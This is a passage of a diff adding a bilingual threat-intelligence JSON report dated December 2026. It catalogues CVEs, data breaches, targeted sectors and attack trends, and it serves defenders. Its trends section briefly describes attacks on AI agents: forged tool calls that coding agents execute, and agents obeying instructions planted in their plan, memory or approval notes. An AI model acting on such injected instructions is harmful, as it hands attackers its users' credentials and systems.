+        ]
+      },
+      {
+        "cve_id": "CVE-2026-100961",
+        "cvss_score": 7.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "NVIDIA NVTabular",
+        "affected_product_vendor": "NVIDIA",
+        "vulnerability_type": {
+          "en": [
+            "Unsafe reflection",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Réflexion non sécurisée",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Unsafe reflection in NVTabular workflows allows arbitrary code execution on the victim machine with the user's privileges.",
+          "fr": "Réflexion non sécurisée dans les workflows NVTabular permettant l'exécution de code arbitraire sur la machine de la victime avec les privilèges de l'utilisateur."
+        },
+        "mitre_attack_ttps_id": [
+          "T1204.002",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-141209",
+        "cvss_score": 6.9,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla JoomProject 1.0.0–6.3.0",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "Exposure of private information (CWE-359)"
+          ],
+          "fr": [
+            "Exposition d'informations privées (CWE-359)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Disclosure of project owners' email addresses and names, enabling targeted phishing lists, credential spraying and fraud, with GDPR notification implications.",
+          "fr": "Divulgation des adresses e-mail et noms des propriétaires de projets, permettant la constitution de listes de phishing ciblé, du credential spraying et de la fraude, avec des implications de notification RGPD."
+        },
+        "mitre_attack_ttps_id": [
+          "T1589",
+          "T1566"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-141208",
+        "cvss_score": 5.1,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla JoomInvoice 1.0.0–6.6.1",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "Stored cross-site scripting (CWE-79)"
+          ],
+          "fr": [
+            "Cross-site scripting stocké (CWE-79)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Stored XSS executing in administrators' browsers allows session cookie theft, back-office takeover and fraudulent invoice or quote creation. Fixes an incomplete patch of CVE-2026-136374.",
+          "fr": "Une XSS stockée s'exécutant dans les navigateurs des administrateurs permet le vol de cookies de session, la prise de contrôle du back-office et la création frauduleuse de factures ou devis. Corrige un patch incomplet de CVE-2026-136374."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1539"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-52910",
+        "cvss_score": "N/A",
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Apereo CAS (SpEL injection, no CVE) and Linux kernel LPE / container escape",
+        "affected_product_vendor": "Apereo / Linux",
+        "vulnerability_type": {
+          "en": [
+            "Expression language injection",
+            "Local privilege escalation",
+            "Container escape"
+          ],
+          "fr": [
+            "Injection de langage d'expression",
+            "Élévation de privilèges locale",
+            "Évasion de conteneur"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Unauthenticated SpEL injection in Apereo CAS (patched September 2026 without a CVE) enables command execution; CVE-2026-52910 was attempted post-exploitation for local privilege escalation and container escape. Impact includes theft of MFA seeds, Kerberos keytabs and SAML/OAuth/JWT signing keys.",
+          "fr": "Une injection SpEL non authentifiée dans Apereo CAS (corrigée en septembre 2026 sans CVE) permet l'exécution de commandes ; CVE-2026-52910 a été tentée en post-exploitation pour l'élévation de privilèges locale et l'évasion de conteneur. L'impact inclut le vol de seeds MFA, de keytabs Kerberos et de clés de signature SAML/OAuth/JWT."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1068",
+          "T1552.001"
+        ]
+      }
+    ]
+  },
+  "data_breaches": [
+    {
+      "victim": "DoorDash",
+      "sector": "Retail_and_Consumer",
+      "country": "United States",
+      "records_count": 2739000000,
+      "data_types": {
+        "en": [
+          "Names",
+          "Email addresses",
+          "Phone numbers",
+          "Physical delivery addresses",
+          "Dasher delivery counts and signup dates",
+          "Referral bonus amounts"
+        ],
+        "fr": [
+          "Noms",
+          "Adresses e-mail",
+          "Numéros de téléphone",
+          "Adresses physiques de livraison",
+          "Nombre de livraisons et dates d'inscription des Dashers",
+          "Montants de primes de parrainage"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://databreaches.net/2026/12/07/doordash-data-breach-leaks-over-273m-customers-addresses/"
+    },
+    {
+      "victim": "IDScan.net, Persona, CLEAR, Intellicheck, ID.me (identity verification sector)",
+      "sector": "Technology_and_Telecom",
+      "country": "United States",
+      "records_count": 153000000,
+      "data_types": {
+        "en": [
+          "Driver's licence scans (front/back)",
+          "Identity document images",
+          "Infrared and ultraviolet document captures",
+          "Personal identity data of US and Canadian residents including senior government officials"
+        ],
+        "fr": [
+          "Scans de permis de conduire (recto/verso)",
+          "Images de documents d'identité",
+          "Captures infrarouge et ultraviolet",
+          "Données d'identité personnelles de résidents américains et canadiens, dont des responsables gouvernementaux de haut rang"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://krebsonsecurity.com/2026/12/lawmakers-probe-data-security-at-id-verification-firms/"
+    },
+    {
+      "victim": "Woolworths Australia",
+      "sector": "Retail_and_Consumer",
+      "country": "Australia",
+      "records_count": 10300000,
+      "data_types": {
+        "en": [
+          "Customer personal data (fields not fully disclosed)",
+          "Names and contact details"
+        ],
+        "fr": [
+          "Données personnelles de clients (champs non entièrement divulgués)",
+          "Noms et coordonnées"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.abc.net.au/news/2026-12-07/woolworths-hack-customer-data-on-dark-web/107468870"
+    },
+    {
+      "victim": "SOS Oxygène",
+      "sector": "Healthcare_and_Life_Sciences",
+      "country": "France",
+      "records_count": 710000,
+      "data_types": {
+        "en": [
+          "Patient identity data",
+          "Contact details",
+          "Health and home-care data (claimed, not confirmed)"
+        ],
+        "fr": [
+          "Données d'identité des patients",
+          "Coordonnées",
+          "Données de santé et de prise en charge à domicile (revendiquées, non confirmées)"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://infonewscyber.fr/info/sos-oxygene-confirme-une-cyberattaque-710-000-patients-revendiques-7b98bc312d7ef803"
+    },
+    {
+      "victim": "UNHCR (UN Refugee Agency)",
+      "sector": "Nonprofit_and_NGO",
+      "country": "Global",
+      "records_count": 660000,
+      "data_types": {
+        "en": [
+          "Refugee identity data (names, dates of birth, nationalities)",
+          "Contact details",
+          "Sensitive health information (140,000 individuals)",
+          "Assistance case administrative data across eleven countries"
+        ],
+        "fr": [
+          "Données d'identité des réfugiés (noms, dates de naissance, nationalités)",
+          "Coordonnées",
+          "Informations de santé sensibles (140 000 personnes)",
+          "Données administratives de dossiers d'assistance dans onze pays"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://therecord.media/unhcr-says-660000-impacted-data-breach-refugees"
+    },
+    {
+      "victim": "Mégalis Bretagne",
+      "sector": "Government_and_Defense",
+      "country": "France",
+      "records_count": 76600,
+      "data_types": {
+        "en": [
+          "Names and surnames",
+          "Email addresses",
+          "Phone numbers",
+          "Postal addresses",
+          "Job titles and grades",
+          "Password hashes",
+          "Administrative files"
+        ],
+        "fr": [
+          "Noms et prénoms",
+          "Adresses e-mail",
+          "Numéros de téléphone",
+          "Adresses postales",
+          "Fonctions et grades",
+          "Empreintes de mots de passe",
+          "Fichiers administratifs"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://mastox.eu/@Ced_haurus/117746298799916149"
+    },
+    {
+      "victim": "Apereo CAS users (US logistics firm, US insurer, multinational insurer)",
+      "sector": "Business_Services",
+      "country": "United States",
+      "records_count": 9000,
+      "data_types": {
+        "en": [
+          "Authentication credentials and passwords",
+          "Active Directory service account secrets",
+          "Certificate keys",
+          "Approximately 9,000 MFA credentials",
+          "Application data"
+        ],
+        "fr": [
+          "Identifiants et mots de passe d'authentification",
+          "Secrets de comptes de service Active Directory",
+          "Clés de certificats",
+          "Environ 9 000 identifiants MFA",
+          "Données applicatives"
+        ]
+      },
+      "threat_actor": "AI-assisted Apereo CAS intruder",
+      "financial_impact_usd": null,
+      "source_url": "https://cyberscoop.com/crowdstrike-apereo-hacks-open-source-ai-tools/"
+    },
+    {
+      "victim": "Liberty Mutual",
+      "sector": "Finance",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Customer identity data",
+          "Email and postal addresses",
+          "Possible insurance policy data"
+        ],
+        "fr": [
+          "Données d'identité des clients",
+          "Adresses e-mail et postales",
+          "Données de police d'assurance possibles"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.bleepingcomputer.com/news/security/liberty-mutual-investigates-data-breach-after-hackers-email-customers/"
+    },
+    {
+      "victim": "Monash IVF",
+      "sector": "Healthcare_and_Life_Sciences",
+      "country": "Australia",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Fertility and patient records",
+          "Identity and contact data",
+          "Treatment history",
+          "Sensitive medical data"
+        ],
+        "fr": [
+          "Dossiers de fertilité et de patients",
+          "Données d'identité et de contact",
+          "Historique de traitements",
+          "Données médicales sensibles"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.bleepingcomputer.com/news/security/monash-ivf-data-breach-exposes-fertility-patient-data/"
+    },
+    {
+      "victim": "Mixpanel",
+      "sector": "Technology_and_Telecom",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Customer account identifiers",
+          "Usage metadata",
+          "Event data",
+          "Integration tokens"
+        ],
+        "fr": [
+          "Identifiants de comptes clients",
+          "Métadonnées d'usage",
+          "Données d'événements",
+          "Jetons d'intégration"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.bleepingcomputer.com/news/security/mixpanel-discloses-new-security-breach-impacting-customers/"
+    },
+    {
+      "victim": "LG Energy Solution / LG Group (LG CNS, LG Electronics)",
+      "sector": "Industry_and_Manufacturing",
+      "country": "South Korea",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Internal engineering and production data (at risk)",
+          "Intellectual property",
+          "HR and supplier data",
+          "VDI and enterprise system access"
+        ],
+        "fr": [
+          "Données internes d'ingénierie et de production (à risque)",
+          "Propriété intellectuelle",
+          "Données RH et fournisseurs",
+          "Accès VDI et systèmes d'entreprise"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://securityaffairs.com/204874/hacking/lg-energy-solution-resumes-production-at-seven-plants-after-global-cyberattack.html"
+    },
+    {
+      "victim": "Transnet Port Terminals",
+      "sector": "Critical_Infrastructure",
+      "country": "South Africa",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Commercial and customer data (at risk)",
+          "Port operations data",
+          "NAVIS operational systems isolated"
+        ],
+        "fr": [
+          "Données commerciales et clients (à risque)",
+          "Données d'exploitation portuaire",
+          "Systèmes opérationnels NAVIS isolés"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://securityaffairs.com/204834/cyber-crime/transnet-declares-force-majeure-after-cyber-incident-disrupts-south-african-ports.html"
+    },
+    {
+      "victim": "Artex (autonomous LLM pentest tool) and its users",
+      "sector": "Security",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Infrastructure secrets",
+          "Credentials accessible from the agent host",
+          "Arbitrary command execution on the hosting system"
+        ],
+        "fr": [
+          "Secrets d'infrastructure",
+          "Identifiants accessibles depuis l'hôte de l'agent",
+          "Exécution de commandes arbitraires sur le système hôte"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.healthcareinfosecurity.com/researchers-trick-artex-ai-hacking-tool-into-hacking-itself-a-33634"
+    },
+    {
+      "victim": "Valve Corporation (Source 1 engine)",
+      "sector": "Hospitality_and_Entertainment",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Proprietary source code (Portal 2, L4D2)",
+          "Player Steam credentials and session tokens at risk",
+          "Payment information stored in the client"
+        ],
+        "fr": [
+          "Code source propriétaire (Portal 2, L4D2)",
+          "Identifiants Steam et jetons de session des joueurs à risque",
+          "Informations de paiement stockées dans le client"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://mastodon.social/@GraceTechNerd/117747442202237269"
+    },
+    {
+      "victim": "Helsana",
+      "sector": "Healthcare_and_Life_Sciences",
+      "country": "Switzerland",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Insured persons' data (nature not disclosed)"
+        ],
+        "fr": [
+          "Données d'assurés (nature non communiquée)"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://mastobot.ping.moi/@cyberveille/117746565619950076"
+    },
+    {
+      "victim": "Project Gutenberg",
+      "sector": "Education_and_Research",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "No confirmed user personal data exfiltrated",
+          "Internal administrative systems exposed",
+          "Website content modified with malicious links"
+        ],
+        "fr": [
+          "Aucune donnée personnelle d'utilisateur confirmée comme exfiltrée",
+          "Systèmes administratifs internes exposés",
+          "Contenu du site modifié avec des liens malveillants"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://beyondmachines.net/event_details/project-gutenberg-remains-offline-following-security-breach-and-website-defacement-3-s-j-g-n/gD2P6Ple2L"
+    },
+    {
+      "victim": "American Bar Association",
+      "sector": "Business_Services",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Internal business data",
+          "Member account information (names, professional contacts, membership status)"
+        ],
+        "fr": [
+          "Données métier internes",
+          "Informations de comptes membres (noms, coordonnées professionnelles, statut d'adhésion)"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://beyondmachines.net/event_details/american-bar-association-website-offline-following-ai-powered-malicious-activity-z-g-r-f-f/gD2P6Ple2L"
+    },
+    {
+      "victim": "HashiCorp",
+      "sector": "Technology_and_Telecom",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Release-signing keys for Terraform and Vault",
+          "CI environment cryptographic material"
+        ],
+        "fr": [
+          "Clés de signature des releases Terraform et Vault",
+          "Matériel cryptographique de l'environnement CI"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.aikido.dev/blog/stolen-hashicorp-release-keys-users-at-risk"
+    },
+    {
+      "victim": "Hong Kong Baptist Hospital",
+      "sector": "Healthcare_and_Life_Sciences",
+      "country": "Hong Kong",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Full names",
+          "Dates of birth",
+          "Correspondence addresses",
+          "Email addresses",
+          "Phone numbers",
+          "Gender"
+        ],
+        "fr": [
+          "Noms complets",
+          "Dates de naissance",
+          "Adresses de correspondance",
+          "Adresses e-mail",
+          "Numéros de téléphone",
+          "Genre"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://beyondmachines.net/event_details/hong-kong-baptist-hospital-reports-data-breach-exposing-personal-information-p-l-5-4-7/gD2P6Ple2L"
+    },
+    {
+      "victim": "NRG Energy",
+      "sector": "Critical_Infrastructure",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Names",
+          "Addresses",
+          "Dates of birth"
+        ],
+        "fr": [
+          "Noms",
+          "Adresses",
+          "Dates de naissance"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://www.bleepingcomputer.com/news/security/nrg-energy-discloses-data-breach-exposing-customer-information/"
+    },
+    {
+      "victim": "Intraco / iChange",
+      "sector": "Finance",
+      "country": "Singapore",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Database environment access (scope unconfirmed)",
+          "No full card numbers, cryptograms or PINs stored per the company"
+        ],
+        "fr": [
+          "Accès aux environnements de bases de données (périmètre non confirmé)",
+          "Aucun numéro de carte complet, cryptogramme ni PIN stocké selon l'entreprise"
+        ]
+      },
+      "threat_actor": null,
+      "financial_impact_usd": null,
+      "source_url": "https://beyondmachines.net/event_details/intraco-confirms-ichange-data-breach-disrupting-payment-services-g-g-2-9-8/gD2P6Ple2L"
+    },
+    {
+      "victim": "Brixhub (stolen-data search engine)",
+      "sector": "Security",
+      "country": "France",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Aggregated personal data from prior breaches",
+          "Credentials",
+          "Email addresses",
+          "Contact details"
+        ],
+        "fr": [
+          "Données personnelles agrégées issues de fuites antérieures",
+          "Identifiants",
+          "Adresses e-mail",
+          "Coordonnées"
+        ]
+      },
+      "threat_actor": "Brixhub operators (three suspects indicted)",
+      "financial_impact_usd": null,
+      "source_url": "https://www.lemonde.fr/pixels/article/2026/12/07/trois-hommes-soupconnes-de-gerer-brixhub-un-moteur-de-recherche-de-donnees-volees-mis-en-examen_6819110_4408996.html"
+    },
+    {
+      "victim": "Meridian Bioscience (claimed)",
+      "sector": "Healthcare_and_Life_Sciences",
+      "country": "United States",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Unconfirmed — leak-site claim without sample or volume"
+        ],
+        "fr": [
+          "Non confirmé — revendication sans échantillon ni volume"
+        ]
+      },
+      "threat_actor": "Vortex",
+      "financial_impact_usd": null,
+      "source_url": "https://www.ransomlook.io//group/vortex"
+    },
+    {
+      "victim": "Nestlé (claimed, partial)",
+      "sector": "Retail_and_Consumer",
+      "country": "Switzerland",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Unconfirmed — partial publication without disclosed nature or volume"
+        ],
+        "fr": [
+          "Non confirmé — publication partielle sans nature ni volume divulgués"
+        ]
+      },
+      "threat_actor": "The Cabal",
+      "financial_impact_usd": null,
+      "source_url": "https://www.ransomlook.io//group/the%20cabal"
+    },
+    {
+      "victim": "Mandom (Malaysia) Sdn. Bhd (claimed)",
+      "sector": "Retail_and_Consumer",
+      "country": "Malaysia",
+      "records_count": null,
+      "data_types": {
+        "en": [
+          "Unconfirmed — no data volume or proof disclosed"
+        ],
+        "fr": [
+          "Non confirmé — aucun volume ni preuve communiqué"
+        ]
+      },
+      "threat_actor": "Deadlock",
+      "financial_impact_usd": null,
+      "source_url": "https://www.ransomlook.io//group/deadlock"
+    }
+  ],
+  "target": {
+    "sectors": {
+      "en": [
+        "Critical_Infrastructure",
+        "Government_and_Defense",
+        "Finance",
+        "Healthcare_and_Life_Sciences",
+        "Technology_and_Telecom",
+        "Industry_and_Manufacturing",
+        "Retail_and_Consumer",
+        "Business_Services",
+        "Education_and_Research"
+      ],
+      "fr": [
+        "Infrastructure_Critique",
+        "Gouvernement_et_Défense",
+        "Finance",
+        "Santé_et_Sciences_du_Vivant",
+        "Technologie_et_Télécom",
+        "Industrie_et_Fabrication",
+        "Commerce_de_Détail_et_Consommation",
+        "Services_aux_Entreprises",
+        "Éducation_et_Recherche"
+      ]
+    },
+    "countries": {
+      "en": [
+        "United States",
+        "France",
+        "United Kingdom",
+        "Australia",
+        "Singapore",
+        "South Korea",
+        "South Africa",
+        "Greece",
+        "Estonia",
+        "Switzerland",
+        "Malaysia",
+        "Lebanon",
+        "Canada",
+        "Hong Kong",
+        "Japan"
+      ],
+      "fr": [
+        "États-Unis",
+        "France",
+        "Royaume-Uni",
+        "Australie",
+        "Singapour",
+        "Corée du Sud",
+        "Afrique du Sud",
+        "Grèce",
+        "Estonie",
+        "Suisse",
+        "Malaisie",
+        "Liban",
+        "Canada",
+        "Hong Kong",
+        "Japon"
+      ]
+    },
+    "narrative": {
+      "en": "- **Government & Public Sector:** Mégalis Bretagne (76,600 accounts with password hashes, job titles and grades leaked freely, exposing Breton local authorities and their suppliers to targeted phishing and BEC); the Greek General Secretariat for Information Systems and Digital Governance (intrusion confirmed 4 December, data-copying tools found, suspected North Korean tooling); the US federal ecosystem via CISA KEV CVE-2026-80325 on identity/API management with a 7 December deadline.\n- **Healthcare & Life Sciences:** Meridian Bioscience (Vortex leak-site claim), Mandom-adjacent consumer health not applicable but Monash IVF (fertility patient records, Australia), SOS Oxygène (710,000 French home-care patients claimed), Hong Kong Baptist Hospital (names, DOB, addresses, phones), Helsana (Swiss health insurer), UNHCR (660,000 refugees, including 140,000 with sensitive health data across eleven countries) and the newly emerged RedWire group specifically hunting health systems.\n- **Finance & Insurance:** Liberty Mutual (customer contact data, breach under investigation), iChange/Intraco in Singapore (MAS-licensed payment institution with card, wallet and remittance services suspended after unauthorised database access), three Apereo CAS victims including a US insurer and a multinational insurer (≈9,000 MFA credentials, Kerberos keytabs and SAML/OAuth signing keys stolen), and Lebanon's continued FATF grey-listing raising correspondent-banking and fraud exposure.\n- **Technology, Telecom & Supply Chain:** HashiCorp (Terraform/Vault release-signing keys stolen from CI, undermining artefact trust for every downstream user), Mixpanel (customer analytics data), Apereo CAS open-source SSO, MaxKey (five flaws including a hard-coded JWKS private key), GitLab (CVSS 10.0 RCE), JetBrains TeamCity (auth bypass, actively exploited) and Telia Norge listed among Payoutsking victims.\n- **Industry & Manufacturing:** LG Energy Solution and LG Group (global cyberattack halting seven EV battery plants, VDI and enterprise systems compromised), Transnet Port Terminals in South Africa (force majeure declared, NAVIS systems isolated), and Payoutsking victims including Washington Mills, NTN Bearing, UFP Technologies, Del Monte Foods and Caunton Engineering.\n- **Retail, Consumer & Hospitality:** DoorDash (2.74 billion email addresses, names, phones and delivery addresses — the largest single exposure of the period), Woolworths Australia (10.3M customers), Nestlé (The Cabal partial claim), Mandom Malaysia (Deadlock), Valve/Source 1 source-code leak, and the identity-verification consortium (IDScan.net, Persona, CLEAR, Intellicheck, ID.me) holding 153 million licence scans of US and Canadian residents.\n- **Critical Infrastructure & Energy:** NRG Energy (names, addresses, dates of birth), Transnet port operations, and the Estonian defence-industrial base — Threod Systems (foiled arson) and Milrem Robotics (August fire attack) — attributed by Tallinn to GRU military intelligence, prompting closure of all five Russia border crossings.\n- **Education, Nonprofit & Research:** UNHCR (refugee identity and health data), Project Gutenberg (internal systems exposed, site defaced with malicious links), the American Bar Association (website offline after AI-powered malicious activity), and academic AI-security research (University of Florida prompt-injection study, NeurIPS alignment research) now directly informing defensive controls.",
+      "fr": "- **Gouvernement et secteur public :** Mégalis Bretagne (76 600 comptes avec empreintes de mots de passe, fonctions et grades diffusés librement, exposant les collectivités bretonnes et leurs prestataires au phishing ciblé et à la fraude au président) ; le Secrétariat général grec aux systèmes d'information et à la gouvernance numérique (intrusion confirmée le 4 décembre, outils de copie retrouvés, outillage nord-coréen suspecté) ; l'écosystème fédéral américain via CVE-2026-80325 au KEV de la CISA sur la gestion d'identité et d'API, échéance au 7 décembre.\n- **Santé et sciences de la vie :** Meridian Bioscience (revendication Vortex), Monash IVF (dossiers de fertilité, Australie), SOS Oxygène (710 000 patients français de soins à domicile revendiqués), Hong Kong Baptist Hospital (noms, dates de naissance, adresses, téléphones), Helsana (assureur maladie suisse), le HCR (660 000 réfugiés dont 140 000 avec des données de santé sensibles dans onze pays) et le nouveau groupe RedWire qui cible spécifiquement les systèmes de santé.\n- **Finance et assurance :** Liberty Mutual (données de contact clients, enquête en cours), iChange/Intraco à Singapour (établissement de paiement licencié par la MAS, services de carte, wallet et transfert suspendus après un accès non autorisé aux bases), trois victimes Apereo CAS dont un assureur américain et un assureur multinational (≈9 000 identifiants MFA, keytabs Kerberos et clés de signature SAML/OAuth volés), et le maintien du Liban sur la liste grise du GAFI qui accroît l'exposition bancaire et frauduleuse.\n- **Technologie, télécoms et chaîne d'approvisionnement :** HashiCorp (clés de signature des releases Terraform/Vault volées dans la CI, compromettant la confiance dans les artefacts pour tous les utilisateurs en aval), Mixpanel (données analytiques clients), Apereo CAS (SSO open source), MaxKey (cinq défauts dont une clé privée JWKS codée en dur), GitLab (RCE CVSS 10,0), JetBrains TeamCity (contournement d'authentification activement exploité) et Telia Norge parmi les victimes de Payoutsking.\n- **Industrie et fabrication :** LG Energy Solution et LG Group (cyberattaque mondiale paralysant sept usines de batteries pour véhicules électriques, VDI et systèmes d'entreprise compromis), Transnet Port Terminals en Afrique du Sud (force majeure déclarée, systèmes NAVIS isolés), et les victimes de Payoutsking dont Washington Mills, NTN Bearing, UFP Technologies, Del Monte Foods et Caunton Engineering.\n- **Commerce de détail, consommation et divertissement :** DoorDash (2,74 milliards d'adresses e-mail, noms, téléphones et adresses de livraison — la plus grande exposition de la période), Woolworths Australie (10,3 M de clients), Nestlé (revendication partielle de The Cabal), Mandom Malaisie (Deadlock), la fuite du code source de Valve/Source 1, et le consortium de vérification d'identité (IDScan.net, Persona, CLEAR, Intellicheck, ID.me) détenant 153 millions de scans de permis de résidents américains et canadiens.\n- **Infrastructure critique et énergie :** NRG Energy (noms, adresses, dates de naissance), les opérations portuaires de Transnet, et la base industrielle de défense estonienne — Threod Systems (incendie déjoué) et Milrem Robotics (attaque incendiaire en août) — attribuée par Tallinn au renseignement militaire russe, entraînant la fermeture des cinq points de passage avec la Russie.\n- **Éducation, ONG et recherche :** le HCR (identité et données de santé de réfugiés), Project Gutenberg (systèmes internes exposés, site défiguré avec des liens malveillants), l'American Bar Association (site hors ligne après une activité malveillante assistée par IA), et la recherche académique en sécurité de l'IA (étude de l'Université de Floride sur l'injection de prompts, travaux d'alignement à NeurIPS) qui alimente désormais directement les contrôles défensifs."
+    }
+  },
+  "trends": {
+    "emerging_techniques": {
+      "en": [
+        "AI-assisted cryptanalysis: Anthropic and OpenAI confirm AI-discovered mathematical weaknesses in deployed cryptosystems, driving P-256 deprecation to March 2027 and the Ethereum Foundation's warning that BN254 must be considered insecure",
+        "Agent tool-call injection: malicious API servers forge tool invocations that coding agents execute (fake MIT AI API delivering StealC), and agents comply when instructions sit in their own plan, memory or approval notes rather than the user message",
+        "Identity-provider supply-chain attacks: Apereo CAS SpEL injection, HashiCorp CI signing-key theft, MaxKey hard-coded JWKS key and CISA KEV CVE-2026-80325 all target the trust fabric rather than endpoints",
+        "Closed, non-RaaS extortion crews: Payoutsking operates without affiliates, communicates only over Tox and maintains 139 leak-site victims with 27% average uptime",
+        "Shared phishing infrastructure at scale: six campaigns unified behind 3,000+ domains, defeating domain-by-domain blocklists",
+        "Punycode and SaaS-hosted phishing: IDN homographs on Weebly-class hosting bypass reputation-based filtering",
+        "Mobile screen-streaming malware: TZRat self-enables developer mode and abuses accessibility services to exfiltrate screen content",
+        "AI-assisted intrusion tradecraft: LLM-driven reconnaissance and exploitation in the Apereo CAS campaign, and AI-amplified disinformation per MI6"
+      ],
+      "fr": [
+        "Cryptanalyse assistée par IA : Anthropic et OpenAI confirment des faiblesses mathématiques découvertes par IA dans des cryptosystèmes déployés, accélérant la dépréciation de P-256 à mars 2027 et l'avertissement de la Fondation Ethereum sur BN254",
+        "Injection d'appels d'outils dans les agents : des serveurs d'API malveillants forgent des invocations d'outils que les agents de codage exécutent (fausse API IA du MIT livrant StealC), et les agents obéissent quand l'instruction réside dans leur plan, mémoire ou note d'approbation plutôt que dans le message utilisateur",
+        "Attaques sur la chaîne d'approvisionnement de l'identité : injection SpEL Apereo CAS, vol des clés de signature CI de HashiCorp, clé JWKS codée en dur de MaxKey et CVE-2026-80325 au KEV ciblent la fabrique de confiance plutôt que les postes",
+        "Groupes d'extorsion fermés non-RaaS : Payoutsking opère sans affiliés, communique uniquement via Tox et maintient 139 victimes sur son site de fuite avec 27 % d'uptime moyen",
+        "Infrastructure de phishing mutualisée à l'échelle : six campagnes unifiées derrière plus de 3 000 domaines, mettant en échec les listes de blocage domaine par domaine",
+        "Phishing punycode et hébergé sur SaaS : les homographes IDN sur des hébergeurs de classe Weebly contournent le filtrage par réputation",
+        "Malware mobile de retransmission d'écran : TZRat active lui-même le mode développeur et abuse des services d'accessibilité pour exfiltrer le contenu de l'écran",
+        "Tradecraft d'intrusion assistée par IA : reconnaissance et exploitation pilotées par LLM dans la campagne Apereo CAS, et désinformation amplifiée par IA selon le MI6"
+      ]
+    },
+    "declining_techniques": {
+      "en": [
+        "Domain-by-domain phishing blocklists: shared kits across 3,000+ domains and legitimate SaaS hosting make static lists ineffective",
+        "SMS and TOTP-only MFA: stolen MFA seeds and keytabs in the Apereo CAS breach bypassed second factors at scale",
+        "ECDSA P-256 and RSA-2048 as default trust anchors: Chrome and Edge will warn on P-256 CA chains from March 2027, Microsoft removes root trust in February 2027",
+        "Perimeter-only trust models: identity providers, CI signing keys and service accounts are now the primary intrusion path",
+        "Single-layer email filtering: Aikido's customer incidents show mail filtering must be paired with endpoint and post-click detection",
+        "Unreviewed open-source detection content: SigmaHQ field-name and logic defects create silent blind spots when synchronised without validation",
+        "Unmanaged use of public AI services by developers: fake free API lures and shadow AI now translate directly into credential theft"
+      ],
+      "fr": [
+        "Listes de blocage de phishing domaine par domaine : les kits partagés sur plus de 3 000 domaines et l'hébergement sur des SaaS légitimes rendent les listes statiques inefficaces",
+        "MFA SMS et TOTP uniquement : les seeds MFA et keytabs volés dans la brèche Apereo CAS ont contourné les seconds facteurs à grande échelle",
+        "ECDSA P-256 et RSA-2048 comme ancres de confiance par défaut : Chrome et Edge avertiront sur les chaînes de CA P-256 dès mars 2027, Microsoft retirant sa confiance racine en février 2027",
+        "Modèles de confiance fondés sur le seul périmètre : les fournisseurs d'identité, les clés de signature CI et les comptes de service sont désormais la voie d'intrusion principale",
+        "Filtrage de messagerie à couche unique : les incidents clients d'Aikido montrent qu'il doit être couplé à la détection endpoint et post-clic",
+        "Contenu de détection open source non revu : les défauts de noms de champs et de logique de SigmaHQ créent des angles morts silencieux lorsqu'ils sont synchronisés sans validation",
